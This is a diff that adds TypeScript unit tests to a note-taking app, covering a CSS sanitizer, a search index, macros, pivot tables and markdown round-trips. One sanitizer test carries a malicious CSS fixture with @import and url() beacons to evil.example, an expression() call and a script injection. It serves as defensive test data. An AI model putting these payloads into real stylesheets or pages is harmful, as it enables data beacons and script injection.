@@ -1,5 +1,6 @@
 import test from 'node:test';
 import assert from 'node:assert/strict';
+import type { DatabaseButtonMacro } from '../types';
 
 import {
   applyFilters,
@@ -59,6 +60,19 @@ import {
   parseTaskMetadata,
   toggleTaskInDoc,
 } from './taskHubEngine';
+import {
+  compileEnabledCssSnippets,
+  normalizeCommandSlug,
+  normalizeCustomSlashCommand,
+  sanitizeCustomCss,
+} from './snippetSandbox';
+import { WorkspaceSearchIndex } from './searchIndex';
+import { executeDatabaseMacro, MAX_MACRO_STEPS } from './macroEngine';
+import {
+  buildDatabaseSchemaGraph,
+  computeMultiSeriesChart,
+  computePivotTable,
+} from './pivotEngine';
 import {
   buildKnowledgeGraph,
   buildSidebarTree,
@@ -1323,6 +1337,260 @@ test('markdownCodec round-trips sectionEmbed, audioNote, and pdfEmbed blocks cle
   assert.equal(pdf?.attrs?.src, 'folio-asset://spec-456');
   assert.equal(pdf?.attrs?.title, 'Architecture Spec.pdf');
 });
+
+test('snippetSandbox strips unsafe CSS primitives (@import, url(), expression(), </style>) and normalizes custom slash commands', () => {
+  const malicious = `
+    @import url("https://evil.example/leak.css");
+    body { background: url(https://evil.example/beacon?x=1); width: expression(alert(1)); }
+    </style><script>alert(1)</script>
+    .ProseMirror p { line-height: 1.8; }
+  `;
+  const clean = sanitizeCustomCss(malicious);
+  assert.ok(!/@import/i.test(clean));
+  assert.ok(!/url\s*\(/i.test(clean));
+  assert.ok(!/expression\s*\(/i.test(clean));
+  assert.ok(!/<\/?style|<script/i.test(clean));
+  assert.ok(clean.includes('.ProseMirror p'));
+  assert.ok(clean.includes('line-height: 1.8;'));
+
+  const compiled = compileEnabledCssSnippets([
+    { id: 's1', name: 'Enabled', css: '.a { color: red; }', enabled: true, updatedAt: 1 },
+    { id: 's2', name: 'Disabled', css: '.b { color: blue; }', enabled: false, updatedAt: 1 },
+  ]);
+  assert.ok(compiled.includes('.a { color: red; }'));
+  assert.ok(!compiled.includes('.b { color: blue; }'));
+
+  assert.equal(normalizeCommandSlug('/Daily Standup!!'), 'daily-standup');
+  const cmd = normalizeCustomSlashCommand({
+    command: '///Sprint Review',
+    title: 'Sprint Review',
+    markdown: '## Review\n- [ ] Demo',
+  });
+  assert.equal(cmd.command, 'sprint-review');
+  assert.equal(cmd.title, 'Sprint Review');
+});
+
+test('WorkspaceSearchIndex incrementally caches unchanged pages and re-indexes only modified pages', () => {
+  const ws = createSeedWorkspace();
+  const idx = new WorkspaceSearchIndex();
+
+  const firstSync = idx.sync(ws);
+  assert.ok(firstSync.indexed > 0);
+  assert.equal(firstSync.reused, 0);
+
+  // Second sync with identical workspace reuses 100% of cached entries
+  const secondSync = idx.sync(ws);
+  assert.equal(secondSync.indexed, 0);
+  assert.equal(secondSync.reused, firstSync.total);
+
+  // Mutating a single page's updatedAt triggers incremental re-index of only that page
+  const updatedWs = {
+    ...ws,
+    pages: {
+      ...ws.pages,
+      'page-welcome': {
+        ...ws.pages['page-welcome'],
+        title: 'Welcome to Folio Hyperfast',
+        updatedAt: ws.pages['page-welcome'].updatedAt + 1000,
+      },
+    },
+  };
+  const thirdSync = idx.sync(updatedWs);
+  assert.equal(thirdSync.indexed, 1);
+  assert.equal(thirdSync.reused, firstSync.total - 1);
+
+  const hits = idx.search(updatedWs, 'hyperfast');
+  assert.equal(hits[0]?.pageId, 'page-welcome');
+
+  const dbHits = idx.search(updatedWs, '', { kindFilter: 'database' });
+  assert.ok(dbHits.length >= 1);
+  assert.ok(dbHits.every((h) => h.kind === 'database'));
+});
+
+test('macroEngine runs declarative createRow, updateMatchingRows, appendDailyLog with formula guards and step caps', () => {
+  const ws = createSeedWorkspace();
+  const db = ws.databases['db-product-roadmap'];
+  assert.ok(db);
+  const initialRowCount = db.rowIds.length;
+
+  const macro: DatabaseButtonMacro = {
+    id: 'macro-test-1',
+    name: 'Sprint Intake',
+    icon: '🚀',
+    steps: [
+      {
+        id: 'st-1',
+        type: 'createRow' as const,
+        rowTitle: 'QA Release Checklist',
+        rowIcon: '✅',
+        setValues: {
+          status: 'In Progress',
+          priority: 'High',
+          points: 3,
+          weight: 9999, // read-only formula column — must be ignored
+        },
+      },
+      {
+        id: 'st-2',
+        type: 'updateMatchingRows' as const,
+        matchColumnId: 'status',
+        matchValue: 'Review',
+        setValues: { status: 'Done' },
+      },
+      {
+        id: 'st-3',
+        type: 'appendDailyLog' as const,
+        logText: 'Triggered Sprint Intake macro',
+      },
+    ],
+  };
+
+  const res = executeDatabaseMacro(macro, ws, db.id, { now: 1700000100000 });
+  assert.equal(res.createdRowIds.length, 1);
+  assert.equal(res.databases[db.id].rowIds.length, initialRowCount + 1);
+  const createdRow = res.pages[res.createdRowIds[0]];
+  assert.equal(createdRow.title, 'QA Release Checklist');
+  assert.equal(createdRow.dbValues.points, 3);
+  assert.equal(createdRow.dbValues.weight, undefined, 'Read-only formula column must not be mutated');
+  assert.deepEqual(res.dailyLogLines, ['Triggered Sprint Intake macro']);
+
+  // Enforces MAX_MACRO_STEPS cap cleanly
+  const hugeMacro = {
+    id: 'macro-cap',
+    name: 'Bulk Create',
+    icon: '⚡',
+    steps: Array.from({ length: MAX_MACRO_STEPS + 10 }, (_, i) => ({
+      id: `cap-${i}`,
+      type: 'createRow' as const,
+      rowTitle: `Item ${i}`,
+    })),
+  };
+  const capped = executeDatabaseMacro(hugeMacro, ws, db.id, { now: 1700000200000 });
+  assert.equal(capped.createdRowIds.length, MAX_MACRO_STEPS);
+});
+
+test('pivotEngine computes 2D pivot matrices, multi-series charts, and relational database ER schema graphs', () => {
+  const ws = createSeedWorkspace();
+  const db = ws.databases['db-product-roadmap'];
+  const rows = db.rowIds.map((id) => ws.pages[id]).filter(Boolean);
+  const statusCol = db.columns.find((c) => c.id === 'status');
+  const priorityCol = db.columns.find((c) => c.id === 'priority');
+  const pointsCol = db.columns.find((c) => c.id === 'points');
+
+  const pivotCount = computePivotTable(
+    rows,
+    statusCol,
+    priorityCol,
+    undefined,
+    'count',
+    db.columns,
+    ws.pages,
+    ws.databases
+  );
+  assert.equal(pivotCount.grandTotal, rows.length);
+  assert.equal(
+    pivotCount.rowTotals.reduce((a, b) => a + b, 0),
+    rows.length
+  );
+  assert.equal(
+    pivotCount.colTotals.reduce((a, b) => a + b, 0),
+    rows.length
+  );
+
+  const pivotSum = computePivotTable(
+    rows,
+    statusCol,
+    priorityCol,
+    pointsCol,
+    'sum',
+    db.columns,
+    ws.pages,
+    ws.databases
+  );
+  assert.equal(pivotSum.grandTotal, 28);
+
+  const multiSeries = computeMultiSeriesChart(
+    rows,
+    statusCol,
+    priorityCol,
+    pointsCol,
+    'sum',
+    db.columns,
+    ws.pages,
+    ws.databases
+  );
+  assert.ok(multiSeries.series.length >= 2);
+  assert.ok(multiSeries.buckets.length >= 2);
+  assert.equal(
+    multiSeries.buckets.reduce((acc, b) => acc + b.total, 0),
+    28
+  );
+
+  const schemaGraph = buildDatabaseSchemaGraph(ws.databases, ws.pages);
+  assert.ok(schemaGraph.nodes.length >= 2, 'Seed workspace has at least 2 databases');
+  assert.ok(
+    schemaGraph.edges.some((e) => e.kind === 'relation'),
+    'Schema graph connects databases via Relation edge'
+  );
+  assert.ok(
+    schemaGraph.edges.some((e) => e.kind === 'rollup'),
+    'Schema graph includes Rollup edge'
+  );
+});
+
+test('markdownCodec round-trips dashboardBlock and actionButton blocks cleanly', () => {
+  const ws = createSeedWorkspace();
+  const base = ws.pages['page-welcome'];
+  const pageWithWidgets = {
+    ...base,
+    content: {
+      type: 'doc',
+      content: [
+        {
+          type: 'dashboardBlock',
+          attrs: {
+            title: 'Q4 Engineering KPIs',
+            databaseId: 'db-product-roadmap',
+            metricColumnId: 'points',
+            groupByColumnId: 'status',
+          },
+        },
+        {
+          type: 'actionButton',
+          attrs: {
+            label: 'Add Sprint Task',
+            icon: '🚀',
+            actionKind: 'runMacro',
+            databaseId: 'db-product-roadmap',
+            macroId: 'macro-rm-1',
+            logText: '',
+          },
+        },
+      ],
+    },
+  };
+
+  const md = exportPageToMarkdown(pageWithWidgets);
+  assert.ok(md.includes('<!-- dashboard-block:'));
+  assert.ok(md.includes('<!-- action-button:'));
+
+  const imported = importMarkdownToPageDraft(md, 'Widgets');
+  const nodes = imported.content.content ?? [];
+  const dash = nodes.find((n) => n.type === 'dashboardBlock');
+  const btn = nodes.find((n) => n.type === 'actionButton');
+
+  assert.equal(dash?.attrs?.title, 'Q4 Engineering KPIs');
+  assert.equal(dash?.attrs?.databaseId, 'db-product-roadmap');
+  assert.equal(dash?.attrs?.metricColumnId, 'points');
+  assert.equal(btn?.attrs?.label, 'Add Sprint Task');
+  assert.equal(btn?.attrs?.actionKind, 'runMacro');
+  assert.equal(btn?.attrs?.macroId, 'macro-rm-1');
+
+  const plain = extractPlainTextFromDoc(pageWithWidgets.content);
+  assert.ok(plain.includes('Q4 Engineering KPIs'));
+  assert.ok(plain.includes('Add Sprint Task'));
+});
+
 
 
 
